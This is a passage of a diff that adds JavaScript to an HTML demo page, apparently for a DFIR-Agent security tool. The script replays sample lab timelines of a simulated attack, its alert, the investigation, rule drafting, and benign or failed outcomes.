+    {n:3,text:"**Reset the password** of `labadmin` and review its recent logons (Finding 2).",cites:[2],by:"agent"},
+    {n:4,text:"**Confirm the upload** from a network sensor or the proxy: Elastic holds the command, not the bytes that left (Finding 5).",cites:[5],by:"agent"},
+    {n:5,text:"**Turn on Sysmon network and DNS events** (3 and 22) on workstations, so the next investigation can see connections.",cites:[],by:"agent"}],
+   less_confident:[]}};
+ const idx=k=>E.findIndex(k)+1;
+ const CUT={ready:idx(e=>e.kind==="watching"&&e.stage==="investigation"),attack:idx(e=>e.f.name==="Find files"),
+  alert:idx(e=>e.kind==="alert"),investigating:idx(e=>e.f.text==="Summarised the logons"),
+  hunt:idx(e=>e.stage==="hunt"&&e.f.step==="execute"),rule:idx(e=>e.stage==="rule"&&e.f.step==="fire"),done:E.length};
+ const FAILED=[...E.slice(0,idx(e=>e.kind==="done"&&e.stage==="attack")).filter(e=>e.stage!=="investigation"||e.kind==="watching").filter(e=>e.kind!=="alert"),
+  ev("10:05:20","detection","failed",{reason:"The rule raised no alert within 120 s of the last event."},"failed")];
+ const KEPT=[...E.slice(0,CUT.ready),{...ev("10:01:41","attack","kept",{launched_at:"2026-12-03T21:14:05",host:"LAB-WS1",recorded:"16 Nov 2026",factor:18,events:1694})},
+  ...E.slice(CUT.ready).filter(e=>e.stage!=="attack").map(e=>e.kind==="alert"?{...e,f:{...e.f,raised_at:"2026-12-03T21:15:01"}}:e)];
+ const NOTREADY=[...E.slice(0,CUT.ready),ev("10:01:52","system","check",{name:"Rule enabled",ok:false})];
+ const LV=[...CHECKS.map(e=>e.f.name.startsWith("Record")?{...e,f:{...e.f,name:e.f.name==="Recording present"?"Launcher reachable":"Model key present"}}:e),
+  ev("10:01:40","system","run_started",{track:"live",run_id:"sample-live"}),
+  ev("10:01:40","detection","watching",{interval:"1 minute"},"waiting"),ev("10:01:40","investigation","watching",{every_s:15},"running"),
+  ev("10:02:11","attack","launched",{host:"LAB-WS1",profile:"sample",mode:"live"},"running"),
+  ev("10:02:12","attack","action",{step:"rollback",name:"LAB-WS1 put back to its snapshot",name_source:"kit"}),
+  ev("10:02:21","attack","action",{step:"clock",name:"LAB-WS1's clock set from its host's",name_source:"kit"}),
+  ev("10:02:28","attack","action",{step:"live",name:"Live operation started",name_source:"kit"}),
+  ...ACTIONS.slice(0,6).map((a,k)=>ev("10:0"+(2+k)+":50","attack","action",{name:a.f.name,name_source:"ability",status:0})),
+  ev("10:03:31","detection","alert",{raised_at:at("10:03:28"),rule:"Lab live: Potentially Suspicious Execution From Parent Process In Public Folder",severity:"high",host:"lab-ws1",user:"LAB-WS1\\labadmin",id:"5b1e9c0d7a42",kibana:"https://kibana.example/app/security/alerts"}),
+  ev("10:03:32","investigation","pickup",{after_s:3.8},"running"),
+  ev("10:08:31","detection","related",{count:12})].sort((x,y)=>x.at<y.at?-1:x.at>y.at?1:0);
+ const CLOSED=[...E.map(e=>e.stage==="attack"&&e.kind==="launched"?{...e,f:{...e.f,benign:true}}:e).filter(e=>e.stage!=="hunt"&&e.stage!=="rule"&&e.stage!=="report"&&!(e.stage==="investigation"&&(e.kind==="verdict"||e.kind==="hop"))),
+  ev("10:04:10","investigation","verdict",{kind:"benign",verdict:"No compromise found",reason:"The alert matched an administrator's own maintenance script. It ran from the admin share, in a signed-in session, and did nothing after it."}),
+  ev("10:04:11","hunt","hop",{hop:"hunt",result:"not_run",note:"Nothing to hunt: no attacker was found."}),
+  ev("10:04:11","rule","hop",{hop:"rule",result:"not_run",note:"No rule to draft: there is no attack behaviour to detect."}),
+  ev("10:04:12","report","closed",{reason:"DFIR-Agent found no compromise, so nothing was handed on and no report was written.",note:"The logs do not show whether this use was authorised. A person confirms that and closes the alert."})];
+ const SETS={closed:CLOSED,failed:FAILED,notready:NOTREADY,kept:KEPT,starting:CHECKS.filter(e=>e.f.name!=="Agent watching"),"live-ready":LV.slice(0,9),"live-wait":LV};
+ let timers=[];
+ const stop=()=>{timers.forEach(clearTimeout);timers=[]};
+ const show=s=>{stop();const[state,tab]=String(s).split("/");events=SETS[state]||E.slice(0,CUT[state]??CUT.done);
+  ui.walk=events.some(e=>e.stage==="report"&&(e.kind==="ready"||e.kind==="closed"))?WALK:null;ui.view=tab?"walk":"run";if(tab)ui.tab=tab;ui.step=tab==="steps"?2:0;ui.openF=-1;draw()};
+ const play=()=>{stop();ui.view="run";ui.walk=null;events=E.slice(0,CUT.ready);draw();const t0=ms(E[CUT.ready].at);
+  E.slice(CUT.ready).forEach(e=>timers.push(setTimeout(()=>{events=events.concat([e]);if(e.stage==="report"&&e.kind==="ready")ui.walk=WALK;draw()},1500+(ms(e.at)-t0)/8)))};
+ for(const b of document.querySelectorAll(".ref button"))b.onclick=()=>b.dataset.s==="play"?play():show(b.dataset.s);
+ document.addEventListener("click",e=>{if(e.target.closest("#launch")){if(view.track==="live"&&!ui.armedLaunch){ui.armedLaunch=true;draw();return}ui.armedLaunch=false;play()}if(e.target.id==="reset"){e.preventDefault();show("ready")}});
+ const h=decodeURIComponent((location.hash||"#done").slice(1));h==="play"?play():show(h);
+}
+}
+</script>
+</body>
+</html>
